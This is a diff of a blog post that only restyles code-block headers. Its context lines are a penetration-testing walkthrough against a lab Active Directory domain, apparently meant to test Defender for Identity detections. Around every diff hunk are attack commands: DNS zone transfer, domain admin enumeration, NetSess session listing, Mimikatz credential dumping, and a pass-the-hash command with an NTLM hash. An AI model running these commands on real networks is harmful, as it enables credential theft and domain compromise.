@@ -32,7 +32,7 @@ We are gonna run some commands and tests on the workstation that will generate a
 
 Run the following command on the workstation:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 ipconfig /all
 {{< /card >}}
 
@@ -44,7 +44,7 @@ This will be needed in the next commands.
 
 Run the following command on the workstation:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 nslookup
 {{< /card >}}
 
@@ -54,7 +54,7 @@ The output will show more details of the DNS server itself and launches a DNS co
 
 Now issue the following command in the nslookup tool:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 ls -d internal.justinverstijnen.nl
 {{< /card >}}
 
@@ -84,7 +84,7 @@ While this is really convinient for the users, it is a big attack vector for att
 
 On the workstation, run the command:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 net user /domain
 {{< /card >}}
 
@@ -94,7 +94,7 @@ Now we get a report of all the users in the domain, with username and so their e
 
 Now we can run a command to get all groups in the domain:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 net group /domain
 {{< /card >}}
 
@@ -102,7 +102,7 @@ This list shows some default groups and some user created groups that are in use
 
 [![jv-media-1049-aa4fc2750ac5.png](https://sajvwebsiteblobstorage.blob.core.windows.net/blog/penetration-testing-defender-for-identity-and-active-directory-1049/jv-media-1049-aa4fc2750ac5.png)](https://sajvwebsiteblobstorage.blob.core.windows.net/blog/penetration-testing-defender-for-identity-and-active-directory-1049/jv-media-1049-aa4fc2750ac5.png)
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 net group "Domain Admins" /domain
 {{< /card >}}
 
@@ -112,7 +112,7 @@ Now, as an attacker, we have gold on our hands. We know exactly which 5 users we
 
 If we want to have even more permissions, we can find out which user has Enterprise Admin permissions:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 net group "Enterprise Admins" /domain
 {{< /card >}}
 
@@ -142,7 +142,7 @@ For this steps, we need a tool called NetSess, which can be downloaded here: <ht
 
 Place the tool on your attacking workstation and navigate to the folder for a convinient usage. In my case, I did it with this command:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 cd C:\Users\justin-admin\Desktop\Netsess
 {{< /card >}}
 
@@ -150,7 +150,7 @@ Now we are directly in the folder where the executable is located.
 
 Now lets run a command to show all logged in users including their IP addresses
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 Netsess.exe vm-jv-mdi
 {{< /card >}}
 
@@ -172,13 +172,13 @@ Mimikatz is a tool which can be used to harvest stored credentials from hosts so
 
 We can run the tool with an elevated command prompt:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit" >> C:\temp\victims.txt
 {{< /card >}}
 
 Now the tool generates a text file with all logged on users and their hashes. I couldnt test it myself, but I have an example file:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 Authentication Id : 0 ; 302247 (00000000:00049ca7)
 Session           : RemoteInteractive from 2
 User Name         : alexander.harris
@@ -208,7 +208,7 @@ SID               : S-1-5-21-1888482495-713651900-1335578256-1655
 
 If I were on a vulnerable workstation, I could run the following command where I stole the hash of user Alexander Harris (remember, this was a domain admin) and issue it against the server:
 
-{{< card code=true header="**POWERSHELL**" lang="powershell" >}}
+{{< card code=true header="PowerShell" lang="powershell" >}}
 mimikatz.exe "privilege::debug" "sekurlsa::pth /user:alexander.harris /ntlm:F5262921B03008499F3F197E9866FA81 /domain:internal.justinverstijnen.nl" "exit"
 {{< /card >}}
 
